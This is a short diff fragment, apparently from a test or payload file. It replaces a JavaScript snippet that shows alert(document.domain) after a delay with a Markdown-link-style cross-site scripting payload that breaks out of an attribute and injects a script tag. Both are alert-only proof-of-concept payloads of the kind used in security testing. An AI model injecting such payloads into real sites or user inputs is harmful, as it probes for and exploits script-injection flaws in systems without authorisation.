@@ -1,3 +1,1 @@
-setTimeout(() => {
-    alert(document.domain);
-}, 1000);
+[XSS]("><script>alert('XSS')</script>)
